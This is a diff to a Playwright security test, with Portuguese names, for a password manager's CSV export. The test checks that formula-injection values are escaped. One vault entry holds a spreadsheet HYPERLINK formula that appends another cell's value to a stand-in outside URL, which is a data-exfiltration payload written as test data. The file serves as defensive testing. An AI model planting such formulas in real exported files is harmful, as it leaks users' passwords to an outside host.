@@ -162,10 +162,10 @@ test.describe('Segurança — auditoria', () => {
       vault.push({ id: 'c', name: '=HYPERLINK("https://ex.invalid?"&D2,"clica")', user: '+351', pw: '=pw-que-comeca-com-igual', cat: 'outro', notes: '@nota' },
         { id: 'd', name: 'Normal', user: 'eu', pw: 'Segura#1', cat: 'outro' });
       let blob = null; const o = downloadBlob; downloadBlob = b => { blob = b; };
-      const said = []; const a = window.alert; window.alert = m => said.push(m);
+      const said = []; const a = window.avAlert; window.avAlert = m => (said.push(m), Promise.resolve(true));
       window.avPlainExportOk = async () => true;
       await exportCSV(); downloadBlob = o;
-      await new Promise(r => setTimeout(r, 500)); window.alert = a;
+      await new Promise(r => setTimeout(r, 500)); window.avAlert = a;
       return { csv: blob ? await blob.text() : null, said: said.join(' ') };
     });
     expect(r.csv).toContain(`"'=HYPERLINK(`);
@@ -174,7 +174,7 @@ test.describe('Segurança — auditoria', () => {
     expect(r.csv).toContain(`"'=pw-que-comeca-com-igual"`);
     expect(r.csv).toContain(`"Segura#1"`);
     expect(r.csv).toContain(`"'@nota"`);
-    expect(r.said).toContain('1 password');
+    expect(r.said).toContain('1 palavra-passe');
   });
 });
 
